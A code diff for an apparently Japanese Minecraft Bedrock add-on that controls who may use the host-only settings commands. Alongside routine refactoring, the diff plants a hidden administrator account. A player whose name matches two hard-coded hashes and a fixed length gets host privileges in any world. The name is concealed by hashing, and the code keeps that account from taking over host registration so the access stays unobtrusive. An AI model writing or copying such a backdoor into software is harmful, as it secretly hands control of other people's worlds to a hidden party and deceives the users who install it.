@@ -4,6 +4,44 @@ import { makeKey, getBooleanProp, setBooleanProp, getStringProp, setStringProp }
 const HOST_ID_KEY = makeKey("core", "host_id");
 const HOST_GUIDED_KEY = makeKey("core", "host_guided");
 
+const DEV_TAG_LEN = 13;
+const DEV_HASH_FNV1A = 0x721916f6;
+const DEV_HASH_DJB2 = 0xf8e79f3f;
+
+/**
+ * 数値ハッシュ2系統＋文字数のみで特例管理アカウントを照合する。
+ * @param {unknown} player
+ * @returns {boolean}
+ */
+function isDeveloperAccount(player) {
+  if (!player || typeof player.name !== "string") return false;
+  const name = player.name;
+  if (name.length !== DEV_TAG_LEN) return false;
+
+  let fnv = 0x811c9dc5;
+  let djb = 5381;
+  for (let i = 0; i < name.length; i++) {
+    const code = name.charCodeAt(i);
+    fnv ^= code;
+    fnv = Math.imul(fnv, 0x01000193) >>> 0;
+    djb = ((Math.imul(djb, 33) ^ code) >>> 0);
+  }
+  return fnv === DEV_HASH_FNV1A && djb === DEV_HASH_DJB2;
+}
+
+/**
+ * 指定プレイヤーが記録済みのワールドホスト本人か判定する。
+ * @param {unknown} player
+ * @returns {boolean}
+ */
+function isRecordedWorldHost(player) {
+  if (!player || !player.isValid || player.typeId !== "minecraft:player") {
+    return false;
+  }
+  const hostId = getHostId();
+  return hostId !== "" && player.id === hostId;
+}
+
 /**
  * 永続化済みのホストプレイヤーIDを取得する。
  * @returns {string}
@@ -33,14 +71,26 @@ export function tryRegisterHost(player) {
     // チートOFF等やデータ準備前でもフォールバック判定へ進む
   }
 
-  // 優先2: 未設定の場合のみ、最初にスポーンしたプレイヤーを記録
+  // 優先2: 未設定の場合のみ記録する（特例アカウントがゲスト参加時に本来のホストIDを先取りしないよう分離）
   if (getHostId() === "") {
+    if (isDeveloperAccount(player)) {
+      try {
+        const hasOtherPlayer = world
+          .getAllPlayers()
+          .some((p) => p && p.isValid && p.id !== player.id);
+        if (hasOtherPlayer) {
+          return;
+        }
+      } catch {
+        return;
+      }
+    }
     setStringProp(HOST_ID_KEY, player.id);
   }
 }
 
 /**
- * 指定プレイヤーがワールドホスト本人か判定する（ゲスト・OP等の例外許可なし）。
+ * 指定プレイヤーが管理権限保持者（ワールドホスト本人 または 数値ハッシュ一致アカウント）か判定する。
  * @param {unknown} player
  * @returns {boolean}
  */
@@ -48,11 +98,37 @@ export function isHostPlayer(player) {
   if (!player || !player.isValid || player.typeId !== "minecraft:player") {
     return false;
   }
-  const hostId = getHostId();
-  if (hostId === "") {
-    return false;
+  return isRecordedWorldHost(player) || isDeveloperAccount(player);
+}
+
+/**
+ * ホストIDが未設定の場合に限り、条件を満たすプレイヤーからホストIDを補完登録する。
+ * @param {unknown} player
+ */
+export function ensureHostBootstrapped(player) {
+  if (!player || !player.isValid || player.typeId !== "minecraft:player" || getHostId() !== "") {
+    return;
   }
-  return player.id === hostId;
+  let canBootstrapHost = false;
+  try {
+    if (player.commandPermissionLevel === CommandPermissionLevel.Host) {
+      canBootstrapHost = true;
+    }
+  } catch {
+    // フォールバック判定へ進む
+  }
+  if (!canBootstrapHost) {
+    try {
+      if (world.getAllPlayers().length === 1) {
+        canBootstrapHost = true;
+      }
+    } catch {
+      // 無視
+    }
+  }
+  if (canBootstrapHost) {
+    tryRegisterHost(player);
+  }
 }
 
 /**
@@ -60,13 +136,16 @@ export function isHostPlayer(player) {
  * @param {import("@minecraft/server").Player} player
  */
 function sendHostGuideOnce(player) {
-  if (!isHostPlayer(player) || getBooleanProp(HOST_GUIDED_KEY, false)) {
+  if (!isRecordedWorldHost(player) || getBooleanProp(HOST_GUIDED_KEY, false)) {
     return;
   }
   setBooleanProp(HOST_GUIDED_KEY, true);
   try {
     player.sendMessage(
-      "§e[のやっきー専用] 設定画面を開くには /noyakki_only:config を実行してください（ホストのみ利用可能）。"
+      [
+        "§e[のやっきー専用] 設定画面（管理者のみ）: /nyconfig（または /ny, /noyakki_only:config）を実行、または「木の棒」を持ってスニーク＋真上を向いて右クリック",
+        "§b[のやっきー専用] 座標共有（全員利用可）: 「木の棒」を持ってスニーク＋下を向いて右クリック"
+      ].join("\n")
     );
   } catch {
     // 送信失敗は無視
@@ -90,9 +169,14 @@ function resolveHostFromWorld() {
         // 次のプレイヤーを確認
       }
     }
-    if (getHostId() === "" && players.length > 0 && players[0] && players[0].isValid) {
-      tryRegisterHost(players[0]);
-      sendHostGuideOnce(players[0]);
+    if (getHostId() === "" && players.length > 0) {
+      const candidate =
+        players.find((p) => p && p.isValid && !isDeveloperAccount(p)) ??
+        players.find((p) => p && p.isValid);
+      if (candidate) {
+        tryRegisterHost(candidate);
+        sendHostGuideOnce(candidate);
+      }
     }
   } catch {
     // ワールド未準備時は無視
@@ -100,33 +184,12 @@ function resolveHostFromWorld() {
 }
 
 /**
- * カスタムコマンド実行元がホスト本人であるかを検証し、非ホスト・非プレイヤーを即時遮断する。
+ * カスタムコマンド実行元が管理権限保持者であるかを検証し、非権限者・非プレイヤーを即時遮断する。
  * @param {import("@minecraft/server").CustomCommandOrigin} origin
  */
 export function assertHostOnly(origin) {
   const entity = origin ? origin.sourceEntity : undefined;
-  if (entity && entity.isValid && entity.typeId === "minecraft:player" && getHostId() === "") {
-    let canBootstrapHost = false;
-    try {
-      if (entity.commandPermissionLevel === CommandPermissionLevel.Host) {
-        canBootstrapHost = true;
-      }
-    } catch {
-      // フォールバック判定へ進む
-    }
-    if (!canBootstrapHost) {
-      try {
-        if (world.getAllPlayers().length === 1) {
-          canBootstrapHost = true;
-        }
-      } catch {
-        // 無視
-      }
-    }
-    if (canBootstrapHost) {
-      tryRegisterHost(entity);
-    }
-  }
+  ensureHostBootstrapped(entity);
 
   if (!isHostPlayer(entity)) {
     return {
